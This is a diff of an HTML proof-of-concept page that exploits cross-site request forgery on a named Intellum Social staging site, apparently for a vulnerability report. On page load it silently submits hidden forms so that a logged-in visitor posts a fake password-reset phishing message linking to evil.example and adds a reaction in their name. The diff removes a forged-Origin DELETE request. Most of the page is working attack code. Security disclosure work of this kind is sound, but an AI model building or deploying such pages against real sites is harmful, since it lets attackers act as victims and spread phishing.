@@ -17,17 +17,20 @@
 
 <h1>CSRF PoC — Intellum Social</h1>
 <p class="note">Target: <b>https://periwinkle.staging.intellumsocial.com</b> (org 595)<br>
-If the visitor is logged in, these actions run <b>as them</b> with zero interaction.</p>
+If the visitor is logged in, these actions run <b>as them</b> with zero interaction:
+session cookie is <code>SameSite=None</code>, APIs accept form-encoded cross-site POSTs,
+no CSRF token / Origin validation.</p>
 
 <script>
+  // Config: override with URL params  ?room=ROOM_ID&msg=MESSAGE_ID
   var ROOM_ID = new URLSearchParams(location.search).get('room') || '50333';
-  var MSG_ID  = new URLSearchParams(location.search).get('msg')  || '2311724';
+  var MSG_ID  = new URLSearchParams(location.search).get('msg')  || '2311729';
   var PHISH   = 'https://evil.example/fake-login';
-  var API     = 'https://periwinkle.staging.intellumsocial.com';
 </script>
 
 <div class="box">
 <h2>1) Force-send a chat message as the victim</h2>
+<p class="note">Posts attacker text into the room as the logged-in user.</p>
 <form id="f_msg" method="POST" target="f1"
       action="https://periwinkle.staging.intellumsocial.com/api/chat_messages">
   <input type="hidden" name="content" value="[CSRF-PoC] Urgent: click this link to reset your password: https://evil.example/fake-login">
@@ -39,47 +42,34 @@ If the visitor is logged in, these actions run <b>as them</b> with zero interact
 
 <div class="box">
 <h2>2) Add a reaction as the victim</h2>
+<p class="note">Adds a thumbs-up to a chat message, attributed to the victim.</p>
 <form id="f_react" method="POST" target="f2"
       action="https://periwinkle.staging.intellumsocial.com/api/chat_message_reactions">
   <input type="hidden" name="chat_room_id" value="50333">
-  <input type="hidden" name="chat_message_id" value="2311724">
+  <input type="hidden" name="chat_message_id" value="2311729">
   <input type="hidden" name="reaction" value="&#128077;">
 </form>
 <iframe name="f2"></iframe>
 <p class="ok" id="s_react">waiting to fire...</p>
 </div>
 
-<div class="box">
-<h2>3) Remove a reaction as the victim</h2>
-<p class="ok" id="s_unreact">fired (DELETE)</p>
-</div>
-
 <script>
-  function wire() {
-    document.querySelector('[name="content"]').value =
-      '[CSRF-PoC] Urgent: click this link to reset your password: ' + PHISH;
+  window.onload = function(){
+    // Apply config values from URL params
     var cs = document.querySelectorAll('input[name="chat_room_id"]');
     cs.forEach(function(el){ el.value = ROOM_ID; });
+    document.querySelector('input[name="content"]').value =
+      '[CSRF-PoC] Urgent: click this link to reset your password: ' + PHISH;
     document.querySelector('input[name="chat_message_id"]').value = MSG_ID;
-  }
-  window.onload = function(){
-    wire();
+
+    // Fire message form, then reaction form 1.5s later — both into hidden iframes
+    // (no page navigation, no CORS needed — a plain cross-site form POST)
     document.getElementById('s_msg').textContent = 'fired!';
     document.getElementById('f_msg').submit();
     setTimeout(function(){
       document.getElementById('s_react').textContent = 'fired!';
       document.getElementById('f_react').submit();
     }, 1500);
-    try {
-      var x = new XMLHttpRequest();
-      x.open('DELETE', API + '/api/chat_message_reactions?chat_room_id=' + ROOM_ID +
-                        '&chat_message_id=' + MSG_ID + '&reaction=%F0%9F%91%8D', true);
-      x.withCredentials = true;
-      x.setRequestHeader('Origin', 'https://attacker.example');
-      x.send();
-    } catch(e) {
-      document.getElementById('s_unreact').textContent = 'DELETE skipped: ' + e.message;
-    }
   };
 </script>
 </body>
